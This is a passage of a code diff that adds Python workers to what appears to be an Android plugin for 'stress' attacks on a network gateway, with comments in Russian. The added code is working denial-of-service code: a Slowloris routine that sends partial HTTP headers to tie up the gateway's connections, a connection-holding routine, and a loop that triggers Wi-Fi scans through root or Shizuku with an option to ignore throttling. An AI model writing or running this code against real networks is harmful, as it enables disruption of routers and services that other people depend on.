+            time.sleep(0.3)
+            with self.stats_lock:
+                self.stats["hold"] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error("Hold (Mixed)", e)
+        finally:
+            if sock:
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+
+    def _slowloris_once(self, idx):
+        sock = None
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(1.5)
+            sock.connect((self.gateway, self.port))
+            sock.send(b"GET / HTTP/1.1\r\nHost: " + self.gateway.encode() + b"\r\n")
+            for _ in range(2):
+                sock.send(f"X-b-{random.randint(1,99)}: a\r\n".encode())
+                time.sleep(0.2)
+            with self.stats_lock:
+                self.stats["hold"] += 1
+        except Exception as e:
+            if idx == 0 and random.random() < 0.05:
+                self._record_error("Slowloris (Mixed)", e)
+        finally:
+            if sock:
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+
+    def _l2_once(self, idx):
+        try:
+            if self.has_shizuku:
+                self.shizuku("cmd wifi start-scan")
+            elif self.has_root:
+                self.root("cmd wifi start-scan")
+            with self.stats_lock:
+                self.stats["l2"] += 1
+        except Exception as e:
+            self._record_error("L2 (Mixed)", e)
+
+    # ------------------- L2-воркер -------------------
+
+    def _l2_worker(self, idx):
+        if not (self.has_root or self.has_shizuku):
+            self.toast("❌ L2 требует Root или Shizuku!")
+            self._log("L2 воркер остановлен: нет привилегий", "ERR")
+            return
+
+        cmd = "cmd wifi start-scan"
+        while not self.stop_flag:
+            try:
+                if self.has_shizuku:
+                    self.shizuku(cmd)
+                elif self.has_root:
+                    self.root(cmd)
+                else:
+                    self.shell(cmd)
+                time.sleep(1.0)
+                with self.stats_lock:
+                    self.stats["l2"] += 1
+                if not self.throttle_ignore:
+                    time.sleep(0.05)
+            except Exception as e:
+                self._record_error("L2", e)
+                break
+
+    # ------------------- Очистка при выгрузке -------------------
+
+    def on_plugin_unload(self):
+        self._stop_stress()
+        with self.sockets_lock:
+            for sock in list(self.sockets):
+                try:
+                    sock.close()
+                except Exception:
+                    pass
+            self.sockets.clear()
